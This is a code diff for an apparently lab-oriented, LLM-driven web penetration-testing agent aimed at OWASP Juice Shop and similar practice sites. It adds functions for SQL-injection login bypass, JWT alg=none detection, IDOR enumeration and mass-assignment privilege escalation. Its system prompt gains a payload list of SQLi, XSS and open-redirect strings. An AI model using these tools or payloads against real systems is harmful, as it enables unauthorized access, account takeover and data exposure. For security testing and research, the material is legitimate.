@@ -21,16 +21,22 @@ import requests
 VLLM_URL = "http://127.0.0.1:8000/v1/chat/completions"
 MODEL_NAME = "havoc0x"
 UA = "Mozilla/5.0 (SecurityResearch; authorized-lab-test)"
-MAX_STEPS = 8
+MAX_STEPS = 12
 TIMEOUT = 15
 
 TARGETS = [
-    "https://ginandjuice.shop/",
+    "http://localhost:3000/",
+    "http://localhost:3000/rest/products/search?q=apple",
+    "http://localhost:3000/api/Products",
+    "http://localhost:3000/api/Products/1",
+    "http://localhost:3000/api/Feedbacks",
+    "http://localhost:3000/api/Users/1",
+    "http://localhost:3000/api/BasketItems/1",
+    "http://localhost:3000/rest/user/login",
+    "http://localhost:3000/api/Users",
+    "http://localhost:3000/#/search",
     "https://ginandjuice.shop/catalog",
-    "https://ginandjuice.shop/catalog/product?productId=1",
-    "https://juice-shop.herokuapp.com/",
     "https://juice-shop.herokuapp.com/rest/products/search?q=apple",
-    "http://zero.webappsecurity.com/login.html",
 ]
 
 SESSION = requests.Session()
@@ -129,6 +135,141 @@ def tool_test_param(args):
     except Exception as e:
         return "ERROR: %s" % e
 
+def _jwt_decode(tok):
+    """Decode JWT header+payload (tanpa verify) -> (header, payload, sig) atau None."""
+    import base64
+    parts = tok.split(".")
+    if len(parts) != 3:
+        return None
+    def b64(s):
+        s += "=" * (-len(s) % 4)
+        try: return json.loads(base64.urlsafe_b64decode(s).decode("utf-8", "ignore"))
+        except Exception: return None
+    return b64(parts[0]), b64(parts[1]), parts[2]
+
+def tool_test_login(args):
+    """Auth bypass: POST kredensial (SQLi/bypass) ke endpoint login, deteksi login sukses.
+    args: url, email/user param, payload (mis. ' OR 1=1--), password opsional."""
+    url = fix_url(args.get("url"))
+    email = args.get("email") or args.get("user") or args.get("payload") or "' OR 1=1--"
+    pw = args.get("password", "x")
+    efield = args.get("email_field", "email"); pfield = args.get("password_field", "password")
+    if not url: return "ERROR: need url"
+    try:
+        body = {efield: email, pfield: pw}
+        r = SESSION.post(url, json=body, timeout=TIMEOUT, allow_redirects=False)
+        txt = r.text[:1500]
+        # tanda login sukses: token/authentication di response, atau set-cookie sesi
+        tok_m = re.search(r'"(?:token|authentication|access_token)"\s*:\s*"([^"]{20,})"', txt)
+        got_token = bool(tok_m) or bool(re.search(r'\btoken\b.*[A-Za-z0-9_\-]{20,}\.', txt))
+        set_cookie = r.headers.get("Set-Cookie", "")
+        session_cookie = bool(re.search(r"(session|token|jwt|auth)", set_cookie, re.I))
+        # bypass terbukti kalau payload injeksi + dapat token (status 200) tanpa kredensial valid
+        auth_bypass = bool((got_token or session_cookie) and r.status_code in (200, 201, 302) and
+                           any(s in str(email) for s in ["'", "--", " OR ", "||", "1=1"]))
+        out = {"login_url": url, "status": r.status_code, "payload_email": str(email)[:60],
+               "got_token": got_token, "set_session_cookie": session_cookie,
+               "auth_bypass_confirmed": auth_bypass,
+               "token_sample": (tok_m.group(1)[:60] + "...") if tok_m else None,
+               "resp_snippet": txt[:160]}
+        return json.dumps(out)
+    except Exception as e:
+        return "ERROR: %s" % e
+
+def tool_test_cookie_jwt(args):
+    """Analisa token/cookie: JWT alg=none / lemah / klaim role/saldo bisa dimanipulasi.
+    args: token (string JWT) ATAU url (buat ambil Set-Cookie/token dari login response)."""
+    tok = args.get("token")
+    try:
+        if not tok and args.get("url"):
+            url = fix_url(args.get("url"))
+            r = SESSION.post(url, json={"email": args.get("email", "' OR 1=1--"), "password": "x"},
+                             timeout=TIMEOUT, allow_redirects=False)
+            m = re.search(r'"(?:token|authentication|access_token)"\s*:\s*"([^"]{20,})"', r.text)
+            if m: tok = m.group(1)
+            else:
+                ck = r.headers.get("Set-Cookie", "")
+                mm = re.search(r"(?:token|jwt|session)=([^;]+)", ck, re.I)
+                tok = mm.group(1) if mm else None
+        if not tok:
+            return json.dumps({"error": "no token found", "jwt_weak_confirmed": False})
+        dec = _jwt_decode(tok)
+        if not dec:
+            return json.dumps({"is_jwt": False, "token_sample": tok[:60], "jwt_weak_confirmed": False})
+        header, payload, sig = dec
+        alg = (header or {}).get("alg", "")
+        alg_none = str(alg).lower() in ("none", "")
+        # klaim sensitif yang bisa dimanipulasi (role/admin/saldo/email)
+        sensitive = {}
+        p = payload or {}
+        for k in list(p.keys()):
+            if re.search(r"role|admin|is_?admin|balance|saldo|wallet|amount|email|user", str(k), re.I):
+                sensitive[k] = p[k]
+        # JWT lemah: alg none (bisa forging bebas) ATAU klaim role/saldo ada di payload (editable kalau sig lemah)
+        jwt_weak = bool(alg_none)
+        out = {"is_jwt": True, "alg": alg, "alg_none": alg_none,
+               "sensitive_claims": sensitive, "has_role_or_balance_claim": bool(sensitive),
+               "jwt_weak_confirmed": jwt_weak, "sig_len": len(sig),
+               "note": "alg=none -> token bisa di-forge tanpa secret (fatal)" if alg_none else
+                       ("payload punya klaim role/saldo -> target manipulasi" if sensitive else "no obvious weakness")}
+        return json.dumps(out)
+    except Exception as e:
+        return "ERROR: %s" % e
+
+def tool_test_idor(args):
+    """IDOR/broken access: akses resource milik ID lain tanpa otorisasi.
+    args: url_template (pakai {id}) atau url+id_values (list), opsional cookie/token header.
+    Terbukti kalau >=2 id beda balas 200 dengan data berbeda (bisa baca punya orang lain)."""
+    url = fix_url(args.get("url"))
+    if not url: return "ERROR: need url"
+    ids = args.get("id_values") or args.get("ids") or [1, 2, 3]
+    if isinstance(ids, str):
+        ids = [x.strip() for x in ids.split(",") if x.strip()]
+    tok = args.get("token")
+    headers = {"Authorization": "Bearer %s" % tok} if tok else {}
+    base = re.sub(r"/\d+(?=/?$|\?)", "/{id}", url) if "{id}" not in url else url
+    try:
+        seen = []; bodies = {}
+        for i in ids[:5]:
+            u = base.replace("{id}", str(i)) if "{id}" in base else (url.rstrip("/") + "/" + str(i))
+            r = SESSION.get(u, headers=headers, timeout=TIMEOUT, allow_redirects=False)
+            seen.append((str(i), r.status_code, len(r.text)))
+            bodies[str(i)] = r.text[:400]
+        ok = [(i, st, ln) for (i, st, ln) in seen if st == 200 and ln > 20]
+        distinct_bodies = len(set(bodies[i] for i, st, ln in ok)) if ok else 0
+        idor = bool(len(ok) >= 2 and distinct_bodies >= 2 and not tok)  # tanpa auth tapi bisa baca banyak objek beda
+        return json.dumps({"url_base": base, "tried": seen, "accessible_without_auth": len(ok),
+                           "distinct_bodies": distinct_bodies, "idor_confirmed": idor,
+                           "note": "multiple objects readable w/o auth -> IDOR/broken access" if idor else "no clear IDOR"})
+    except Exception as e:
+        return "ERROR: %s" % e
+
+def tool_test_mass_assignment(args):
+    """Mass assignment / privilege-escalation: kirim field terlarang (role/isAdmin/saldo)
+    saat register/update, cek apakah diterima (fatal: jadi admin / saldo naik).
+    args: url, method(POST/PUT), base_fields(dict), evil_field, evil_value."""
+    url = fix_url(args.get("url"))
+    if not url: return "ERROR: need url"
+    method = (args.get("method") or "POST").upper()
+    base = args.get("base_fields") or {"email": "ma_%d@test.local" % (abs(hash(url)) % 99999), "password": "Passw0rd!1"}
+    ef = args.get("evil_field") or "role"
+    ev = args.get("evil_value", "admin")
+    tok = args.get("token")
+    headers = {"Authorization": "Bearer %s" % tok} if tok else {}
+    try:
+        payload = dict(base); payload[ef] = ev
+        fn = SESSION.post if method == "POST" else SESSION.put
+        r = fn(url, json=payload, headers=headers, timeout=TIMEOUT, allow_redirects=False)
+        txt = r.text[:800]
+        # terbukti kalau response echo balik field terlarang dgn nilai kita (diterima server)
+        accepted = bool(re.search(r'"%s"\s*:\s*"?%s"?' % (re.escape(ef), re.escape(str(ev))), txt, re.I))
+        return json.dumps({"url": url, "status": r.status_code, "evil_field": ef, "evil_value": ev,
+                           "field_accepted_in_response": accepted,
+                           "mass_assignment_confirmed": bool(accepted and r.status_code in (200, 201)),
+                           "resp_snippet": txt[:200]})
+    except Exception as e:
+        return "ERROR: %s" % e
+
 def tool_run_code(args):
     import subprocess as _sp
     code = args.get("code", "")
@@ -148,7 +289,10 @@ def tool_run_code(args):
         return "ERROR: %s" % ex
 
 TOOLS = {"get_headers": tool_get_headers, "get_body_summary": tool_get_body_summary,
-         "probe_path": tool_probe_path, "test_param": tool_test_param, "run_code": tool_run_code}
+         "probe_path": tool_probe_path, "test_param": tool_test_param,
+         "test_login": tool_test_login, "test_cookie_jwt": tool_test_cookie_jwt,
+         "test_idor": tool_test_idor, "test_mass_assignment": tool_test_mass_assignment,
+         "run_code": tool_run_code}
 
 SYSTEM = (
     "You are an autonomous web application penetration tester working on an AUTHORIZED lab target. "
@@ -163,7 +307,18 @@ SYSTEM = (
     '- get_body_summary {"url":"..."}  -> title, forms, input names, internal links, query params\n'
     '- probe_path {"base":"<origin>","path":"/x"}  -> HTTP status of a path\n'
     '- test_param {"url":"...","param":"id","payload":"\'"}  -> inject payload; returns xss_unescaped_confirmed / sql_error_signature / sql_time_blind_confirmed / open_redirect_confirmed (these booleans are the ONLY proof of a bug).\n'
+    '- test_login {"url":"<login endpoint>","email":"\' OR 1=1--","password":"x"}  -> POST login with an injection/bypass; returns auth_bypass_confirmed=true if it yields a token/session without valid creds (FATAL: admin/auth bypass).\n'
+    '- test_cookie_jwt {"url":"<login endpoint>"} or {"token":"<jwt>"}  -> inspect the session token; returns jwt_weak_confirmed=true if alg=none (forgeable) and flags role/balance claims that enable privilege or balance manipulation.\n'
+    '- test_idor {"url":"<obj url ending in an id>","id_values":[1,2,3]}  -> fetch several object ids without auth; returns idor_confirmed=true if multiple distinct objects are readable (broken access / read other users data).\n'
+    '- test_mass_assignment {"url":"<register/update endpoint>","evil_field":"role","evil_value":"admin"}  -> send a forbidden field; returns mass_assignment_confirmed=true if the server accepts it (privilege escalation / balance tamper).\n'
     '- run_code {"code":"<python>"}  -> WRITE YOUR OWN tool. Runs your Python in a sandbox (requests available; lab hosts only, no file write, no shell, ~18s). print() findings.\n\n'
+    "PAYLOAD ARSENAL (these are proven building blocks — PICK and ADAPT to the target param/context, do not fire blindly; always read the test_param flags afterwards):\n"
+    "- SQLi: '  |  ' OR 1=1--  |  ' OR SLEEP(5)--  |  ')) OR SLEEP(5)-- -  |  apple')) UNION SELECT sql,2 FROM sqlite_master--  |  1' AND '1'='1\n"
+    "- XSS: '  |  \"><script>alert(1)</script>  |  <img src=x onerror=alert(1)>  |  \"><svg onload=alert(1)>  |  javascript:alert(1)\n"
+    "- Open-redirect: //evil.example/  |  https://evil.example/  |  /\\evil.example  |  https:evil.example\n"
+    "- Auth bypass (test_login, FATAL): email=' OR 1=1--  |  admin' OR '1'='1  |  admin'--  |  ' OR 1=1 LIMIT 1--  -> logs in as first/admin user without a password.\n"
+    "- Cookie/JWT (test_cookie_jwt, FATAL): check alg=none (forge any user/role), or a role/balance claim in the token you could tamper to escalate privilege or inflate balance/saldo.\n"
+    "Strategy: start with a single quote ' to see if input is unsanitised, then escalate to a class-specific payload. For login forms, try SQLi auth-bypass with test_login. After any login, inspect the token with test_cookie_jwt. If one vector fails, SWITCH class or param instead of repeating.\n\n"
     "HARD RULES:\n"
     "- NEVER claim a result from a tool you did not call. Only state what the tool output actually shows.\n"
     '- The "verdict" field MUST be EXACTLY one of two strings: "vulnerable" or "not_confirmed". NEVER put a flag name (like "xss_unescaped_confirmed" or "open_redirect_confirmed") as the verdict, and NEVER combine with "|". Flag names go in "vuln_class", not "verdict".\n'
